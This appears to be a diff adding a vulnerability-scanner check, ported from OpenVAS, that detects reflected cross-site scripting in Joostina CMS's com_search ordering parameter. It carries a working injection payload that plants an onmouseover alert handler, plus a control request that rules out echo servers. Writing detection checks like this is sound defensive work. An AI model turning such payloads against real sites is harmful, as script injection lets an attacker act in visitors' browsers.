@@ -1,0 +1,110 @@
+# Joostina index.php com_search ordering parameter reflected cross-site scripting (no CVE)
+#
+# Joostina's search component (index.php?option=com_search) writes the ordering parameter into the page without
+# encoding it, so a value that closes the attribute and adds an onmouseover handler is returned as markup.
+#
+# Detection (QoD 75, read-only): for each of /joostina, /cms and "", GET
+# <dir>/index.php?option=com_search&searchword=xss&ordering="  onmouseover=alert(<token>) style=position:fixed;...,
+# where <token> is random. The reply must be a 200 that carries "Joostina CMS" and the handler unescaped. Control: the
+# same value sent to a random absent .php file of the same directory must not be reflected, so echo servers that
+# reflect every request are not reported (fail-closed). Only a harmless alert call is reflected; nothing is stored.
+#
+# Ported from OpenVAS/Greenbone NVT 2011/gb_joostina_45732.nasl (GPL-2.0-only)
+# (the NVT body is the source of this check); improvement: random marker (instead of document.cookie) and an
+# absent-file reflection control.
+uid: 7d2c85a1-4e03-49b6-a8f7-1c60b3e92d54
+name: "Joostina index.php com_search ordering parameter reflected cross-site scripting"
+description: |
+  The search component of Joostina CMS returns the ordering parameter without encoding it, which allows script
+  injection into the page of a user who follows a crafted link.
+
+  This check requests the search page with an ordering value that closes the attribute and adds an onmouseover
+  handler carrying a random marker, and reports the site when the 200 reply, which carries the Joostina CMS title,
+  returns that handler unescaped. The same value sent to a random absent file must not be reflected. Nothing is stored
+  on the target.
+cves: []
+severity: medium
+category: xss
+confidence_base: 0.30
+tags: [joostina, cms, xss, reflected]
+services: [http, https]
+author: noctis
+version: "1.0.0"
+references:
+  # OpenVAS/Greenbone NASL 2011/gb_joostina_45732.nasl (GPL-2.0-only)
+  - "https://www.securityfocus.com/bid/45732"
+
+steps:
+  - id: gen
+    action: script
+    code: |
+      #{ tok: "nx" + rand_hex(6), ctl: "nx" + rand_hex(6) }
+    store_as: g
+
+  - id: init-probe
+    action: set_var
+    var_name: probe
+    var_value: {status: 0, body: ""}
+    loop:
+      var: item
+      over:
+        - dir: /joostina
+        - dir: /cms
+        - dir: ""
+
+  - id: probe
+    action: http_request
+    method: GET
+    port: "{{port}}"
+    path: "{{item.dir}}/index.php?option=com_search&searchword=xss&ordering=%22%20onmouseover=alert({{g.tok}})%20style=position:fixed;top:0;left:0;width:100%;height:100%;%22"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 10
+    store_as: probe
+
+  - id: check
+    action: script
+    code: |
+      let b = if type_of(probe.body) == "string" { probe.body } else { "" };
+      let mark = "\" onmouseover=alert(" + g.tok + ") style=position:fixed";
+      #{ ok: probe.status == 200 && b.contains(mark) && b.contains("Joostina CMS") }
+    store_as: m
+
+  - id: init-ctl
+    action: set_var
+    var_name: ctl
+    var_value: {status: 0, body: ""}
+
+  - id: control
+    action: http_request
+    method: GET
+    port: "{{port}}"
+    path: "{{item.dir}}/{{g.ctl}}.php?option=com_search&searchword=xss&ordering=%22%20onmouseover=alert({{g.tok}})%20style=position:fixed;top:0;left:0;width:100%;height:100%;%22"
+    condition: "m.ok"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 10
+    store_as: ctl
+
+  - id: verdict
+    action: script
+    code: |
+      let b = if type_of(ctl.body) == "string" { ctl.body } else { "" };
+      let mark = "\" onmouseover=alert(" + g.tok + ") style=position:fixed";
+      #{ ok: m.ok && ctl.status > 0 && !b.contains(mark) }
+    store_as: v
+
+  - id: report
+    action: match
+    source: v.ok
+    pattern: "^true$"
+    condition: "v.ok"
+    on_match:
+      finding:
+        title: "Joostina reflected cross-site scripting: {{item.dir}}/index.php"
+        description: "{{item.dir}}/index.php returned the ordering parameter inside an unescaped onmouseover handler, while the same value sent to a random absent file was not reflected."
+        remediation: "Update Joostina to a release that encodes the ordering parameter of the search component."
+        confidence_delta: 0.45
+        qod: 75
+        evidence: "GET {{item.dir}}/index.php?option=com_search with a marker handler in ordering on port {{port}} returned the handler unescaped; a random absent file did not reflect it"
+      stop: true
